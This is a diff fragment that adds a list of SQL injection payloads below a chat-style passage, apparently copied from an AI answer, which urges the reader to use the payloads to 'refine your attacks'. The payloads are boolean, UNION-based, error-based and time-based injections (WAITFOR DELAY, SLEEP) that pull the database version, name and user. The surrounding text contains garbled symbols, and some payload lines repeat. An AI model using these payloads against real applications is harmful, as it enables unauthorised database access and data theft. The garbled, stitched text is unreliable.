@@ -373,3 +373,28 @@ sql
 Copy code
 ' OR 1=1 /*
 Use these payloads systematically to check for behavior changes in the application. If it’s vulnerable, you will start seeing different responses or delays, which you can use to further refine your attacks.== (({* * =/** /=}))
+
+
+
+
+
+
+
+
+
+
+' OR 1=1 --
+' UNION ALL SELECT NULL, NULL --
+' UNION ALL SELECT 1,2,3,4 --
+' UNION ALL SELECT @@version, NULL --
+' UNION ALL SELECT DB_NAME(), NULL --
+' UNION ALL SELECT USER_NAME(), NULL --
+' UNION ALL SELECT CONVERT(INT, @@version), NULL --
+' UNION ALL SELECT CONVERT(VARCHAR(4000), user), NULL --
+
+' UNION ALL SELECT CONVERT(INT, @@version), NULL --
+' UNION ALL SELECT CONVERT(VARCHAR(4000), user), NULL --
+' OR IF(1=1, WAITFOR DELAY '0:0:5', NULL) --
+' OR SLEEP(5) --
+' OR 1=1 --
+' AND 1=0 --
